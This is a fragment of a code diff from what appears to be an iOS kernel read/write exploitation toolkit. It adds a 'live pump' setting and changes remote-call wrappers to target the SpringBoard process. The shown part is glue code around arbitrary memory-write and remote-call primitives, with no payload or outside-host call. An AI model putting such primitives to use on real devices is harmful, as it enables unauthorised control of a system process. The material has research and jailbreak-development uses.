 
+void krw_duo_general_set_live_pump(BOOL enabled, unsigned sliceMs) {
+    pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
+    pthread_mutex_lock(&gRCDuoGeneral.mutex);
+    if (enabled) {
+        if (sliceMs < 5) sliceMs = 5;
+        if (sliceMs > RCDuoLivePumpMaxMs) sliceMs = RCDuoLivePumpMaxMs;
+        gRCDuoGeneral.livePumpMs = sliceMs;
+    }
+    /* Asked for once a second: only a change has to wake the session. */
+    if (gRCDuoGeneral.livePump != enabled) {
+        gRCDuoGeneral.livePump = enabled;
+        pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    }
+    pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+}
+
 BOOL krw_duo_general_call_address(uint64_t address, const uint64_t *args,
                                   uint64_t *result, NSError **error) {
     if (terminus_backend_is_helper_client()) {
@@ -12585,20 +13111,22 @@ BOOL krw_duo_general_write(uint64_t address, const void *buffer, size_t size,
 
 BOOL krw_duo_remotecall_getpid(pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
-    return RCRunDuoRemoteCall(NO, NO, NO, NO, NO, nil, remotePID, logger,
-                              error);
+    return RCRunDuoRemoteCall(NO, NO, NO, NO, NO, "SpringBoard", nil, remotePID,
+                              logger, error);
 }
 
 BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                          krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(YES, NO, NO, NO, NO, progress, NULL, logger,
-                              error);
+    return RCRunDuoRemoteCall(YES, NO, NO, NO, NO, "SpringBoard", progress, NULL,
+                              logger, error);
 }
 
 BOOL krw_duo_five_icon_demo(krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(NO, YES, NO, NO, NO, nil, NULL, logger, error);
+    return RCRunDuoRemoteCall(NO, YES, NO, NO, NO, "SpringBoard", nil, NULL,
+                              logger, error);
 }
 
 BOOL krw_duo_memory_probe(krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(NO, NO, YES, NO, YES, nil, NULL, logger, error);
+    return RCRunDuoRemoteCall(NO, NO, YES, NO, YES, "SpringBoard", nil, NULL,
+                              logger, error);
 }
